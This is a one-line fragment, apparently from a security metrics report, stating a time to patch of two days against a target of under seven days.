 Time to patch: 2 days (target: &lt; 7 days)
